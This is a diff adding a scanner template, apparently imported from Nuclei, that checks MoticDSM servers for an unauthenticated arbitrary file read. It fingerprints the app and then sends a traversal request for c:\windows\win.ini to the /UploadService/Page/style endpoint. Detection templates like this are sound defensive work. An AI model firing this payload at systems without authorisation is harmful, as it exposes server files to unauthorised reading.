@@ -1,0 +1,46 @@
+id: motic-dsm-arbitrary-file-read
+name: MoticDSM - Arbitrary File Read
+author: s4e-io
+severity: high
+description: Motic Digital Slide Management System style has an arbitrary file reading vulnerability. Unauthenticated attackers can exploit this vulnerability to read important system files, leaving the website in a highly insecure state.
+tags:
+- moticdsm
+- lfi
+- file-read
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/qq_41904294/article/details/141219553
+- https://blog.csdn.net/weixin_44337800/article/details/141328430
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /UploadService/Page/ HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /UploadService/Page/style?f=c:\windows\win.ini HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body,"bit app support","fonts","extensions")
+    - contains(content_type,"text/css")
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "Motic") && (status_code_1 == 200))
